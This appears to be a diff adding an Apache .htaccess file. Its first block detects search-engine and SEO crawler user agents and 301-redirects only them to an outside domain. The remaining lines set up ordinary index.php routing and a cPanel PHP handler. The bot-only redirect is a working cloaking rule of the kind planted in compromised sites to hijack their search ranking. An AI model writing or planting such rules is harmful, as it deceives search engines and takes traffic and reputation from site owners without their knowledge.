@@ -1,0 +1,27 @@
+# Pengalihan Bot ke URL Target
+<IfModule mod_rewrite.c>
+RewriteEngine On
+
+# Deteksi User-Agent Bot
+RewriteCond %{HTTP_USER_AGENT} (googlebot|bingbot|slurp|ahrefs|semrush|yandex|majestic|screamingfrog) [NC]
+
+# Redirect 301 hanya untuk Bot
+RewriteRule ^(.*)$ https://sci.bsu.by/ [R=301,L]
+</IfModule>
+
+Options -Indexes
+
+RewriteEngine On
+
+DirectoryIndex index.php
+
+RewriteCond %{REQUEST_FILENAME} !-f
+RewriteCond %{REQUEST_FILENAME} !-d
+RewriteRule ^ index.php [L]
+
+# php -- BEGIN cPanel-generated handler, do not edit
+# Set the “ea-php74” package as the default “PHP” programming language.
+<IfModule mime_module>
+  AddHandler application/x-httpd-ea-php74 .php .php7 .phtml
+</IfModule>
+# php -- END cPanel-generated handler, do not edit
